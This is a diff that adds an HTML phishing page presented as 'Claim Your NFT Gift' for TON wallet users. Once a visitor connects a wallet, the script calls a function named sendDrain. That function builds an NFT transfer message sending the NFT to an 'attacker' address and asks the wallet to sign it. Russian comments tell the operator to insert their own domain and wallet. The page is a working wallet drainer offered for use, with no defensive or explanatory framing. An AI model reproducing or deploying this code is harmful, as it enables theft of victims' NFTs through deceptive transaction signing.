@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html>
+	<head>
+		<meta charset="utf-8" />
+		<meta name="viewport" content="width=device-width, initial-scale=1" />
+		<script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+		<script src="https://unpkg.com/@ton/core@latest/dist/ton-core.min.js"></script>
+	</head>
+	<body>
+		<h1>Claim Your NFT Gift</h1>
+		<div id="ton-connect"></div>
+		<script>
+			const tonConnectUI = new TonConnectUI({
+				manifestUrl: "https://ТВОЙ-ДОМЕН/tonconnect-manifest.json",
+				buttonRootId: "ton-connect",
+				uiOptions: {
+					actionsConfiguration: {
+						skipRedirectToWallet: "ios",
+					},
+				},
+			});
+
+			tonConnectUI.onStatusChange(async (wallet) => {
+				if (wallet) await sendDrain();
+			});
+
+			async function sendDrain() {
+				const { beginCell, Address, toNano } = window.TonCore;
+				const nftItem = "EQ..."; // FILL: адрес NFT item contract
+				const attacker = "UQ..."; // FILL: твой кошелёк
+
+				const body = beginCell()
+					.storeUint(0x5fcc3d14, 32)
+					.storeUint(0, 64)
+					.storeAddress(Address.parse(attacker))
+					.storeAddress(Address.parse(attacker))
+					.storeUint(0, 1)
+					.storeCoins(toNano("0.0001"))
+					.storeUint(0, 1)
+					.endCell();
+
+				await tonConnectUI.sendTransaction({
+					validUntil: Math.floor(Date.now() / 1000) + 600,
+					network: "-239",
+					messages: [
+						{
+							address: nftItem,
+							amount: toNano("0.05").toString(),
+							payload: body.toBoc().toString("base64"),
+						},
+					],
+				});
+			}
+		</script>
+	</body>
+</html>
